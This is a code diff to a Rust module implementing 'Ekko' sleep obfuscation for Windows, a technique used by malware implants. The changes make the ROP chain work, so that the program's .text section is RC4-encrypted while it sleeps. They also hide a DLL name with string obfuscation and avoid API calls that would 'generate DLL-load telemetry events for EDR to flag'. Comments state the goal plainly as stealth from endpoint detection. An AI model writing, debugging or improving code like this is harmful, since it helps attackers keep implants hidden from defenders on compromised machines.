@@ -6,7 +6,7 @@
 //!
 //! # How It Works
 //! 1. Create timer queue with callbacks
-//! 2. Set up ROP chain: VirtualProtect → Encrypt → Sleep → Decrypt → VirtualProtect
+//! 2. Set up ROP chain: VirtualProtect  Encrypt  Sleep  Decrypt  VirtualProtect
 //! 3. Use NtContinue to execute ROP gadgets
 //! 4. Memory is encrypted while sleeping - EDR sees garbage
 //!
@@ -31,7 +31,7 @@ use winapi::{
     shared::ntdef::PVOID,
     um::{
         errhandlingapi::GetLastError,
-        libloaderapi::{GetModuleHandleA, GetProcAddress, LoadLibraryA},
+        libloaderapi::{GetModuleHandleA, GetProcAddress},
         synchapi::{CreateEventW, WaitForSingleObject},
         threadpoollegacyapiset::{CreateTimerQueue, CreateTimerQueueTimer},
         winbase::{INFINITE, DeleteTimerQueue},
@@ -107,15 +107,16 @@ impl SleepObfuscator {
         #[cfg(target_os = "windows")]
         {
             // Verify required functions exist
+            // Use GetModuleHandleA  ntdll and advapi32 are always loaded
             unsafe {
-                let ntdll = CString::new("ntdll.dll").unwrap();
+                let ntdll = CString::new(obfstr::obfstr!("ntdll.dll").to_string()).unwrap();
                 let advapi = CString::new("Advapi32.dll").unwrap();
                 
-                let ntdll_handle = LoadLibraryA(ntdll.as_ptr() as *const i8);
-                let advapi_handle = LoadLibraryA(advapi.as_ptr() as *const i8);
+                let ntdll_handle = GetModuleHandleA(ntdll.as_ptr() as *const i8);
+                let advapi_handle = GetModuleHandleA(advapi.as_ptr() as *const i8);
                 
                 if ntdll_handle.is_null() || advapi_handle.is_null() {
-                    return Err("Failed to load required DLLs".to_string());
+                    return Err("Required DLLs not loaded (ntdll/advapi32)".to_string());
                 }
 
                 // Check for NtContinue
@@ -133,7 +134,7 @@ impl SleepObfuscator {
         }
 
         self.initialized = true;
-        info!("[Ekko] ✓ Sleep obfuscator ready");
+        info!("[Ekko]  Sleep obfuscator ready");
         Ok(())
     }
 
@@ -182,11 +183,41 @@ impl SleepObfuscator {
 
             let mut old_protect: u32 = 0;
 
-            // Get image base and size
+            // Get .text section base and size (NOT entire image)
+            // Encrypting the whole image corrupts the ROP chain, key, and event handle
             let image_base = GetModuleHandleA(null_mut());
             let dos_header = image_base as *mut IMAGE_DOS_HEADER;
             let nt_headers = (dos_header as u64 + (*dos_header).e_lfanew as u64) as *mut IMAGE_NT_HEADERS64;
-            let image_size = (*nt_headers).OptionalHeader.SizeOfImage;
+
+            // Walk section headers to find .text
+            let num_sections = (*nt_headers).FileHeader.NumberOfSections;
+            let section_header_base = (nt_headers as u64
+                + std::mem::size_of::<u32>() as u64  // Signature
+                + std::mem::size_of::<winapi::um::winnt::IMAGE_FILE_HEADER>() as u64
+                + (*nt_headers).FileHeader.SizeOfOptionalHeader as u64
+            ) as *const winapi::um::winnt::IMAGE_SECTION_HEADER;
+
+            let mut text_base: *mut u8 = std::ptr::null_mut();
+            let mut text_size: u32 = 0;
+
+            for i in 0..num_sections {
+                let section = &*section_header_base.add(i as usize);
+                let name = std::str::from_utf8_unchecked(&section.Name);
+                if name.starts_with(".text") {
+                    text_base = (image_base as u64 + section.VirtualAddress as u64) as *mut u8;
+                    text_size = *section.Misc.VirtualSize();
+                    break;
+                }
+            }
+
+            if text_base.is_null() || text_size == 0 {
+                warn!("[Ekko] .text section not found, falling back to normal sleep");
+                self.fallback_sleep(duration_ms);
+                DeleteTimerQueue(h_timer_queue);
+                return;
+            }
+
+            debug!("[Ekko] .text section: {:?} ({} bytes)", text_base, text_size);
 
             // Set up encryption key
             let mut key_buf = self.config.key;
@@ -196,19 +227,23 @@ impl SleepObfuscator {
                 buffer: key_buf.as_mut_ptr() as *mut u16,
             };
 
+            // Target only .text section for encryption
             let mut img = UString {
-                length: image_size,
-                max_length: image_size,
-                buffer: image_base as *mut u16,
+                length: text_size,
+                max_length: text_size,
+                buffer: text_base as *mut u16,
             };
 
             // Resolve required functions
-            let ntdll_str = CString::new("ntdll").unwrap();
+            // Use GetModuleHandleA  not LoadLibraryA  since ntdll, kernel32, and
+            // advapi32 are always loaded in every Windows process. LoadLibraryA would
+            // generate unnecessary DLL-load telemetry events for EDR to flag.
+            let ntdll_str = CString::new("ntdll.dll").unwrap();
             let kernel32_str = CString::new("kernel32.dll").unwrap();
-            let advapi_str = CString::new("Advapi32").unwrap();
+            let advapi_str = CString::new("Advapi32.dll").unwrap();
             
             let rtl_capture_context = GetProcAddress(
-                LoadLibraryA(ntdll_str.as_ptr() as *const i8),
+                GetModuleHandleA(ntdll_str.as_ptr() as *const i8),
                 CString::new("RtlCaptureContext").unwrap().as_ptr() as *const i8,
             ) as u64;
 
@@ -218,22 +253,22 @@ impl SleepObfuscator {
             ) as u64;
 
             let system_function032 = GetProcAddress(
-                LoadLibraryA(advapi_str.as_ptr() as *const i8),
+                GetModuleHandleA(advapi_str.as_ptr() as *const i8),
                 CString::new("SystemFunction032").unwrap().as_ptr() as *const i8,
             ) as u64;
 
             let virtual_protect = GetProcAddress(
-                LoadLibraryA(kernel32_str.as_ptr() as *const i8),
+                GetModuleHandleA(kernel32_str.as_ptr() as *const i8),
                 CString::new("VirtualProtect").unwrap().as_ptr() as *const i8,
             ) as u64;
 
             let wait_for_single_object = GetProcAddress(
-                LoadLibraryA(kernel32_str.as_ptr() as *const i8),
+                GetModuleHandleA(kernel32_str.as_ptr() as *const i8),
                 CString::new("WaitForSingleObject").unwrap().as_ptr() as *const i8,
             ) as u64;
 
             let set_event = GetProcAddress(
-                LoadLibraryA(kernel32_str.as_ptr() as *const i8),
+                GetModuleHandleA(kernel32_str.as_ptr() as *const i8),
                 CString::new("SetEvent").unwrap().as_ptr() as *const i8,
             ) as u64;
 
@@ -254,43 +289,45 @@ impl SleepObfuscator {
             if createtimer_result != 0 {
                 WaitForSingleObject(h_event, 0x32);
 
-                // ROP 1: VirtualProtect to PAGE_READWRITE
+                // ROP 1: VirtualProtect .text to PAGE_READWRITE
                 rop_prot_rw = ctx_thread;
                 rop_prot_rw.Rsp -= 8;
                 rop_prot_rw.Rip = virtual_protect;
-                rop_prot_rw.Rcx = image_base as u64;
-                rop_prot_rw.Rdx = image_size as u64;
+                rop_prot_rw.Rcx = text_base as u64;
+                rop_prot_rw.Rdx = text_size as u64;
                 rop_prot_rw.R8 = 0x04; // PAGE_READWRITE
                 rop_prot_rw.R9 = &mut old_protect as *mut _ as u64;
 
-                // ROP 2: Encrypt memory with SystemFunction032
+                // ROP 2: Encrypt .text with SystemFunction032 (RC4)
                 rop_mem_enc = ctx_thread;
                 rop_mem_enc.Rsp -= 8;
                 rop_mem_enc.Rip = system_function032;
                 rop_mem_enc.Rcx = &mut img as *mut _ as u64;
                 rop_mem_enc.Rdx = &key as *const _ as u64;
 
-                // ROP 3: Sleep with WaitForSingleObject
+                // ROP 3: Sleep with WaitForSingleObject on our EVENT
+                // CRITICAL FIX: Use h_event (waitable object), NOT -1 (process pseudo-handle)
+                // -1 is GetCurrentProcess() which is NOT waitable and returns WAIT_FAILED immediately
                 rop_delay = ctx_thread;
                 rop_delay.Rsp -= 8;
                 rop_delay.Rip = wait_for_single_object;
-                rop_delay.Rcx = -1_isize as u64; // Current process
+                rop_delay.Rcx = h_event as u64; // Waitable event handle
                 rop_delay.Rdx = duration_ms as u64;
 
-                // ROP 4: Decrypt memory  
+                // ROP 4: Decrypt .text (RC4 is symmetric  same call decrypts)
                 rop_mem_dec = ctx_thread;
                 rop_mem_dec.Rsp -= 8;
                 rop_mem_dec.Rip = system_function032;
                 rop_mem_dec.Rcx = &mut img as *mut _ as u64;
                 rop_mem_dec.Rdx = &key as *const _ as u64;
 
-                // ROP 5: VirtualProtect back to PAGE_EXECUTE_READWRITE
+                // ROP 5: VirtualProtect .text back to PAGE_EXECUTE_READ (not RWX  stealth)
                 rop_prot_rx = ctx_thread;
                 rop_prot_rx.Rsp -= 8;
                 rop_prot_rx.Rip = virtual_protect;
-                rop_prot_rx.Rcx = image_base as u64;
-                rop_prot_rx.Rdx = image_size as u64;
-                rop_prot_rx.R8 = 0x40; // PAGE_EXECUTE_READWRITE
+                rop_prot_rx.Rcx = text_base as u64;
+                rop_prot_rx.Rdx = text_size as u64;
+                rop_prot_rx.R8 = 0x20; // PAGE_EXECUTE_READ (better than 0x40 RWX)
                 rop_prot_rx.R9 = &mut old_protect as *mut _ as u64;
 
                 // ROP 6: Signal completion event
@@ -317,7 +354,7 @@ impl SleepObfuscator {
 
                 debug!("[Ekko] Waiting for sleep completion...");
                 WaitForSingleObject(h_event, INFINITE);
-                debug!("[Ekko] ✓ Obfuscated sleep complete");
+                debug!("[Ekko]  Obfuscated sleep complete");
             }
 
             DeleteTimerQueue(h_timer_queue);
@@ -337,39 +374,49 @@ impl SleepObfuscator {
     }
 }
 
-/// Global sleep obfuscator instance
-static mut SLEEP_OBFUSCATOR: Option<SleepObfuscator> = None;
+/// Global sleep obfuscator instance (thread-safe via Mutex)
+static SLEEP_OBFUSCATOR: std::sync::Mutex<Option<SleepObfuscator>> = std::sync::Mutex::new(None);
 
 /// Initialize sleep obfuscation (call once at startup)
 pub fn init() -> bool {
-    unsafe {
-        if SLEEP_OBFUSCATOR.is_some() {
-            return true;
+    let mut guard = match SLEEP_OBFUSCATOR.lock() {
+        Ok(g) => g,
+        Err(e) => {
+            error!("[Ekko] Mutex poisoned: {}", e);
+            return false;
         }
+    };
 
-        let mut obfuscator = SleepObfuscator::new();
-        match obfuscator.init() {
-            Ok(_) => {
-                SLEEP_OBFUSCATOR = Some(obfuscator);
-                true
-            }
-            Err(e) => {
-                error!("[Ekko] Initialization failed: {}", e);
-                false
-            }
+    if guard.is_some() {
+        return true;
+    }
+
+    let mut obfuscator = SleepObfuscator::new();
+    match obfuscator.init() {
+        Ok(_) => {
+            *guard = Some(obfuscator);
+            true
+        }
+        Err(e) => {
+            error!("[Ekko] Initialization failed: {}", e);
+            false
         }
     }
 }
 
 /// Perform obfuscated sleep using global instance
 pub fn ekko_sleep(duration_ms: u32) {
-    unsafe {
-        if let Some(obfuscator) = SLEEP_OBFUSCATOR.as_ref() {
-            obfuscator.obfuscated_sleep(duration_ms);
-        } else {
-            // Fallback
+    let guard = match SLEEP_OBFUSCATOR.lock() {
+        Ok(g) => g,
+        Err(_) => {
             std::thread::sleep(std::time::Duration::from_millis(duration_ms as u64));
+            return;
         }
+    };
+    if let Some(obfuscator) = guard.as_ref() {
+        obfuscator.obfuscated_sleep(duration_ms);
+    } else {
+        std::thread::sleep(std::time::Duration::from_millis(duration_ms as u64));
     }
 }
 
